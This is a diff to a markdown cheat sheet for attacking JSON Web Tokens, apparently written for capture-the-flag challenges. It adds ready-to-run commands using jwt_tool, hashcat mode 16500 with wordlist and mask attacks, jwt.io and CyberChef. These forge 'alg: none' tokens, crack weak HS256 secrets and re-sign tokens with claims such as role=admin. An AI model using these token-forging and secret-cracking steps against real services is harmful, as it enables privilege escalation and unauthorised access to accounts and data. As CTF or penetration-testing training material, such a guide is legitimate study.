@@ -9,7 +9,9 @@ Payload is base64url — **encoded, not encrypted**.
 ```bash
 python scripts/auth/jwt_tool_lite.py decode <token>
 echo '<payload_part>' | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+python jwt_tool.py <token>                                             # standard tool
 ```
+Or paste it into **jwt.io** / **CyberChef** ("JWT Decode").
 Flag or secrets inside? Done (`leak6`). Note claims: `role`, `admin`, `user`, `partner`, `sub`, `exp`.
 
 ## 2. `alg: none` (verifier trusts the header)
@@ -20,6 +22,10 @@ curl -s -H "Authorization: Bearer <forged>" $T/partner/admin
 ```
 Variants if rejected: `"None"`, `"NONE"`, `"nOnE"`; keep/drop the trailing dot; original signature kept.
 
+Standard tools: `python jwt_tool.py <token> -X a` prints all the `none` variants (`-I -pc partner -pv admin`
+to change a claim first). By hand: base64url-encode `{"alg":"none","typ":"JWT"}` and your payload
+(CyberChef "To Base64" with the URL-safe alphabet, then delete the `=`), join with `.` and end with `.`.
+
 ## 3. Weak HMAC secret (HS256)
 ```bash
 python scripts/auth/jwt_tool_lite.py crack <token> --digits 4          # 0000-9999
@@ -29,6 +35,16 @@ john --format=HMAC-SHA256 token.txt --wordlist=...                     # needs j
 # then forge
 python scripts/auth/jwt_tool_lite.py sign <token> --secret 1234 --set role=admin
 ```
+**Standard tools only** (`token.txt` = the whole token on one line):
+```bash
+hashcat -m 16500 -a 0 token.txt wordlists/secrets/jwt-secrets.txt      # wordlist
+hashcat -m 16500 -a 3 token.txt '?d?d?d?d'                             # "four digits" (mask)
+hashcat -m 16500 -a 3 token.txt --increment '?l?l?l?l?l?l'             # short lowercase, 1-6 chars
+hashcat -m 16500 token.txt --show                                      # → <token>:<secret>
+python jwt_tool.py <token> -C -d wordlists/secrets/jwt-secrets.txt     # jwt_tool can crack too
+python jwt_tool.py <token> -S hs256 -p '<secret>' -I -pc role -pv admin   # forge with the secret
+```
+Or forge in **jwt.io** (edit payload, type the secret in the signature box) / **CyberChef** ("JWT Sign").
 
 ## 4. Other classic flaws
 | Attack | Idea |
